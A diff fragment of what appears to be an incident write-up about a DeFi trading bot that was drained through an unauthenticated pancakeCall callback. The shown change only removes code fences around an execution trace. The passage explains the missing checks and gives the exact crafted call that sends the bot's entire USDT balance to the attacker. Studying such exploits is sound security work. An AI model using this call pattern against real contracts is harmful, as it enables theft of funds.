@@ -32,7 +32,6 @@ The bot held **25,912.95 USDT + 22,307.55 BUSD + 5,160.32 USDC + 327.93 WBNB**, 
 
 **The vulnerable code (reconstructed from the trace).** The bot is unverified; the execution trace pins down its behavior:
 
-```
 [39092] Bot::pancakeCall(sender=ContractTest, amount0=25912948173777791158265, amount1=0, data=…)
    ├─ ContractTest::token0()  [staticcall]      → 0x55d3…7955 (USDT)     # reads token0 FROM THE CALLER
    ├─ USDT::transfer(ContractTest, 25912948173777791158265)              # sends amount0 to recipient
@@ -40,7 +39,6 @@ The bot held **25,912.95 USDT + 22,307.55 BUSD + 5,160.32 USDC + 327.93 WBNB**, 
    ├─ ContractTest::token1()  [staticcall]      → 0x55d3…7955 (USDT)     # reads token1 FROM THE CALLER
    ├─ USDT::transfer(ContractTest, 0)                                    # amount1 = 0
    └─ USDT::transfer(Bot, 0)                                             # final settle, amount = 0
-```
 
 Reconstructed behavior: no `require(msg.sender == real pair)` and no `require(sender == address(this))`; `recipient` is decoded from attacker-controlled `data`; `token0()`/`token1()` are read from `msg.sender` (the caller); `amount0`/`amount1` are attacker-chosen and transferred to the attacker. On the attacker side, the test contract's public `token0()`/`token1()` getters return whatever `_token0`/`_token1` were set to, and `swap(...)` is an empty stub, so the bot's "repay" leg does nothing. Calling `Bot.pancakeCall(address(this), USDTAmount, 0, abi.encodePacked(bytes12(0), bytes20(address(this)), bytes32(0), bytes32(0)))` sends the bot's whole USDT balance out.
 
